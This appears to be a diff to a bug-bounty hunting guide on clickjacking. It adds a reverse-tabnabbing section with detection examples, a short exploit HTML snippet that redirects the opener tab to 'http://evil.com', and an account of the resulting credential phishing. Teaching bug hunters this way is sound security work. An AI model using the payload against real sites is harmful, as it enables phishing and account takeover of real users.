@@ -4,7 +4,36 @@ description: Hunt Clickjacking — X-Frame-Options bypass, CSP frame-ancestors b
 sources: hackerone_public
 ---
 
-# HUNT-CLICKJACKING — Clickjacking / UI Redressing
+# HUNT-CLICKJACKING — Clickjacking / UI Redressing / Tabnabbing
+
+## Reverse Tabnabbing
+
+When a page opens a link with `target="_blank"` and the link's `rel` attribute does **not** include `noopener`, the new tab gains access to the opener via `window.opener`.
+
+**Detection:** Search for links with `target="_blank"` missing `rel="noopener"` (or `rel="noreferrer"`):
+```html
+<a href="..." target="_blank" />           <!-- VULNERABLE -->
+<a href="..." target="_blank" rel="" />    <!-- VULNERABLE if rel is empty -->
+<a href="..." target="_blank" rel="noopener" />  <!-- SAFE -->
+```
+
+**Exploit:** Attacker posts a link to a site they control containing:
+```html
+<html>
+<script>
+if (window.opener) window.opener.parent.location.replace('http://evil.com');
+if (window.parent != window) window.parent.location.replace('http://evil.com');
+</script>
+</html>
+```
+
+When the victim clicks the link (opens in new tab), the JS executes and redirects the original tab to a phishing page mimicking the login form. The victim returns to what they think is the original site, re-enters credentials, and the attacker captures them.
+
+**Severity:** Typically Low-Medium on its own. Chainable with phishing to create ATO.
+
+**Reference:** [HackerOne #260278](https://hackerone.com/reports/260278)
+
+## HUNT-CLICKJACKING — Clickjacking / UI Redressing
 
 ## Crown Jewel Targets
 
